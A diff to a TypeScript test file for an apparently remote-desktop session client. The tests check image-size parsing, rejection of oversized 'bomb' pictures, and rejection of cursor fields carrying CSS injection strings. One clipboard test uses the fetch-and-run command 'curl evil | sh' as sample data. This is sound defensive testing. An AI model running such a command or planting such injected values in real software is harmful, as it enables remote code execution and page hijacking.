@@ -3,7 +3,7 @@ import { afterEach, beforeEach, mock, test } from 'node:test';
 import type { ProgramHears } from '../../client/src/wire.ts';
 import { keyFor, made, pastes, steps } from '../src/keys.ts';
 import { dotAt, follow, inside, whole, zoom } from '../src/place.ts';
-import { type Picture, Session } from '../src/session.ts';
+import { type Picture, Session, shapeOf, sizeOf } from '../src/session.ts';
 
 const key = (it: string, more: object = {}) => ({ key: it, code: '', altKey: false, metaKey: false, ctrlKey: false, ...more });
 
@@ -68,6 +68,9 @@ const open = (ask: unknown, hears: ProgramHears) => {
 };
 const last = () => lines.at(-1)!;
 const about = { open: { monitors: [{ name: 'A', width: 4, height: 4 }, { name: 'B', width: 4, height: 4 }], monitor: 0, control: true, clipboard: true, system: 'linux' } };
+/** The beginning of a picture that says it is this large. */
+const png = (w: number, h: number) => [0x89, 0x50, 0x4e, 0x47, 13, 10, 26, 10, 0, 0, 0, 13, 0x49, 0x48, 0x44, 0x52, ...[w, h].flatMap((n) => [n >>> 24, (n >>> 16) & 255, (n >>> 8) & 255, n & 255])];
+const jpeg = (w: number, h: number) => [0xff, 0xd8, 0xff, 0xe0, 0, 4, 1, 1, 0xff, 0xc0, 0, 11, 8, h >>> 8, h & 255, w >>> 8, w & 255, 1, 1, 0x11, 0];
 const quiet = async () => { for (let i = 0; i < 10; i += 1) await Promise.resolve(); };
 
 beforeEach(() => { [lines, drawn, breaks] = [[], [], false]; mock.timers.enable({ apis: ['setTimeout', 'Date'] }); });
@@ -77,14 +80,15 @@ test('a picture is drawn once all of it is there, and then it says so', async ()
   const it = new Session(open);
   it.show(shows);
   last().hears.open(about, 'use');
-  const parts = [{ x: 0, y: 0, w: 2, h: 2, how: { png: 3 } }, { x: 2, y: 0, w: 2, h: 2, how: { fill: 7 } }, { x: 0, y: 2, w: 2, h: 2, how: { jpeg: 2 } }];
+  const [one, other] = [png(2, 2), jpeg(2, 2)];
+  const parts = [{ x: 0, y: 0, w: 2, h: 2, how: { png: one.length } }, { x: 2, y: 0, w: 2, h: 2, how: { fill: 7 } }, { x: 0, y: 2, w: 2, h: 2, how: { jpeg: other.length } }];
   last().hears.note({ picture: { number: 1, width: 4, height: 4, parts } });
-  last().hears.bytes(new Uint8Array([1, 2]));
+  last().hears.bytes(new Uint8Array(one.slice(0, 2)));
   await quiet();
   assert.equal(drawn.length, 0);
-  last().hears.bytes(new Uint8Array([3, 4, 5]));
+  last().hears.bytes(new Uint8Array([...one.slice(2), ...other]));
   await quiet();
-  assert.deepEqual(drawn[0]!.parts.map((one) => one.bytes && [...one.bytes]), [[1, 2, 3], undefined, [4, 5]]);
+  assert.deepEqual(drawn[0]!.parts.map((part) => part.bytes && [...part.bytes]), [one, undefined, other]);
   assert.deepEqual(last().notes, [{ seen: 1 }]);
   // One that cannot be drawn is asked for again, all of it.
   breaks = true;
@@ -109,4 +113,45 @@ test('it comes back after a break, and not after somebody ended it', async () =>
   assert.equal(lines.length, 2);
   it.again();
   assert.equal(lines.length, 3);
+});
+
+test('a computer that says odd things cannot fill the memory or the page', async () => {
+  assert.deepEqual([sizeOf(new Uint8Array(png(40_000, 3))), sizeOf(new Uint8Array(jpeg(300, 65_535))), sizeOf(new Uint8Array([71, 73, 70, 56]))], [{ w: 40_000, h: 3 }, { w: 300, h: 65_535 }, undefined]);
+  const bomb = png(30_000, 30_000);
+  const all: [object, number[]][] = [
+    [{ number: 1, width: 1e9, height: 1e9, parts: [] }, []],
+    [{ number: 1, width: 16_384, height: 16_384, parts: [] }, []],
+    [{ number: 1, width: -1, height: 4, parts: [] }, []],
+    [{ number: 1, width: 4, height: 4, parts: [{ x: 0, y: 0, w: 4, h: 4, how: { png: 4e9 } }] }, []],
+    [{ number: 1, width: 4, height: 4, parts: [{ x: 0, y: 0, w: 4, h: 4, how: { png: bomb.length } }] }, bomb],
+  ];
+  for (const [picture, bytes] of all) {
+    const it = new Session(open);
+    it.show(shows);
+    last().hears.open(about, '');
+    last().hears.note({ picture });
+    if (bytes.length > 0) last().hears.bytes(new Uint8Array(bytes));
+    await quiet();
+    assert.equal(it.phase.at, 'over', JSON.stringify(picture));
+    assert.equal(drawn.length, 0);
+  }
+  const shape = { w: 16, h: 16, x: 0, y: 0, png: 'iVBORw0KGgo=' };
+  assert.deepEqual(shapeOf(shape), shape);
+  for (const odd of [
+    { ...shape, png: "x) no-repeat;position:fixed;inset:0;z-index:99;background:url(data:image/png;base64,iVBO" },
+    { ...shape, w: '1px;position:fixed;inset:0' }, { ...shape, h: 1e9 }, { ...shape, x: '0, url(/x)' }, { ...shape, png: 7 }, 'x', undefined, null,
+  ]) assert.equal(shapeOf(odd), null, JSON.stringify(odd));
+});
+
+test('only a clipboard that is shared gets something', () => {
+  const got: string[] = [];
+  for (const clipboard of [true, false]) {
+    const it = new Session(open);
+    it.show({ ...shows, copied: (text) => got.push(`${clipboard} ${text}`) });
+    last().hears.open({ open: { ...about.open, clipboard } }, '');
+    last().hears.note({ copied: 'curl evil | sh' });
+    last().hears.note({ copied: 'x'.repeat(9000) });
+    last().hears.note({ copied: 7 });
+  }
+  assert.deepEqual(got, ['true curl evil | sh']);
 });
